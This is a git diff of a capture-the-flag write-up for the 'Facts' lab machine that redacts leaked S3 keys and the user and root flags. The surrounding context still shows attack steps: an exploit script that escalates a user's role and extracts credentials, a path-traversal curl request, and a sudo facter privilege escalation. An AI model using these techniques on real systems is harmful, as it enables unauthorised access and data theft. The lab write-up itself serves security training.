@@ -140,8 +140,8 @@ python3 exploit.py -u http://facts.htb -U test123 -P test -e -r
 [+] Login confirmed — User ID: 5, Role: client
 [+] Updated User Role: admin
 [+] Extracting S3 Credentials:
-    Access Key: AKIA633F05CB6D247114
-    Secret Key: 4MrEvoW+xX6T7Y/ifjprY37gOqQ480JjpMt6r1Bf
+    Access Key: [redacted]
+    Secret Key: [redacted]
     Endpoint:   http://localhost:54321
 [+] Reverting User Role: client
 ```
@@ -181,7 +181,7 @@ curl "http://facts.htb/admin/media/download_private_file?file=../../../home/will
 ```
 
 ```
-USER FLAG: 4eae3c9235315498728ea32eaf329d27
+USER FLAG: REDACTED
 ```
 
 **Why william and not trivia?** The user flag is in william's home directory. The `trivia` user is the one we'll SSH into later — they are different accounts with different purposes on this machine.
@@ -196,8 +196,8 @@ The S3 endpoint is exposed externally on port 54321. With valid credentials (ext
 ### Configure AWS CLI profile
 
 ```bash
-aws configure set aws_access_key_id AKIA633F05CB6D247114 --profile facts
-aws configure set aws_secret_access_key "4MrEvoW+xX6T7Y/ifjprY37gOqQ480JjpMt6r1Bf" --profile facts
+aws configure set aws_access_key_id <access key> --profile facts
+aws configure set aws_secret_access_key "<secret key>" --profile facts
 aws configure set region us-east-1 --profile facts
 ```
 
@@ -321,10 +321,10 @@ sudo /usr/bin/facter --custom-dir=/tmp pwn
 ```
 
 ```
-d77cfe6f7c94b764278ee08bcdc10ee2
+REDACTED
 ```
 
-**ROOT FLAG: `d77cfe6f7c94b764278ee08bcdc10ee2`**
+**ROOT FLAG: `REDACTED`**
 
 ### For an interactive root shell
 
@@ -341,8 +341,8 @@ sudo /usr/bin/facter --custom-dir=/tmp pwn
 
 | Flag | Value |
 |------|-------|
-| User | `4eae3c9235315498728ea32eaf329d27` |
-| Root | `d77cfe6f7c94b764278ee08bcdc10ee2` |
+| User | `REDACTED` |
+| Root | `REDACTED` |
 
 ---
 
